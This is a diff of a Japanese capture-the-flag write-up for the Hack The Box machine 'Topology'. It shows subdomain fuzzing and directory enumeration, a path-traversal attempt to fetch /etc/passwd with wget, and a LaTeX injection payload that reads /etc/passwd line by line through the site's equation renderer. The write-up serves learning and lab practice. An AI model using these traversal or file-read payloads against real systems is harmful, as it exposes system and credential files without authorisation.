@@ -86,26 +86,72 @@ PORT      STATE         SERVICE
 http://latex.topology.htb/equation.php
 サブドメインにlatexが付いているので、/etc/hostsに追加する。
 
-## Enumulation
 
-
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ gobuster dir -u crocodile.htb -w ~/wordlist/common.txt                                     
-```
 
 ### サブドメイン探索
 
-サブドメインが無いか探索する。
-サブドメインの辞書は[SecList]([https://github.com/danielmiessler/SecLists/blob/master/Discovery/DNS/subdomains-top1million-5000.txt](https://github.com/danielmiessler/SecLists/blob/master/Discovery/DNS/subdomains-top1million-5000.txt))  を使った。
-( #SecList  は辞書がたくさん入っているgithubリポジトリで便利)
- 
+サブドメインがありそうなので、調べてみる。
+stats.topology.htb を見つけた。
+
+
 ```
 ┌──(kali㉿kali)-[~/htb/topology]
 └─$ sudo wfuzz -w /home/kali/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -c -f wfuzz-output.txt -u "topology.htb" -H "HOST:FUZZ.topology.htb" --hc 301 --hh 6767  
 
+000000061:   200        5 L      9 W        108 Ch      "stats - stats" 
+
+```
+
+画像が貼ってあるサイトだった。
+
+Local file injection ( [[road-not-taken]] 参照)を狙えるかと思ったが、apacheのバージョンで脆弱性を調べても、なさそうだった。
+
+また、wgetで色々な階層を試しても違った。
+wget http://stats.topology.htb/files/../etc/passwd 
+
+```php
+<center>
+	<p><img src="files/network.png" /></p>
+	<p>---</p>
+	<p><img src="files/load.png" /></p>
+</center>
+
+```
+
+## Enumulation
+
+特にこれと言ってみつからず。
+```text
+┌──(kali㉿kali)-[~/htb/topology]
+└─$ gobuster dir -u stats.topology.htb -w ~/SecLists/Discovery/Web-Content/common.txt   
+
+/.hta                 (Status: 403) [Size: 283]
+/.htpasswd            (Status: 403) [Size: 283]
+/.htaccess            (Status: 403) [Size: 283]
+/files                (Status: 301) [Size: 324] [--> http://stats.topology.htb/files/]
+/index.html           (Status: 200) [Size: 108]
+/javascript           (Status: 301) [Size: 329] [--> http://stats.topology.htb/javascript/]
+```
 
 
+## Latex injection
+
+https://gitlab.com/pentest-tools/PayloadsAllTheThings/-/tree/master/LaTeX%20Injection
+
+[このページで](http://latex.topology.htb/equation.php)Latex injectionが成立することがわかった。
+
+ただ、１行づつしか見えないため、
+"\read\file to\line"でシフトさせながら画像化していく。
+
+```
+\newread\file
+\openin\file=/etc/passwd
+
+
+\read\file to\line
+
+\text{\line}
+\closein\file
 ```
 
 
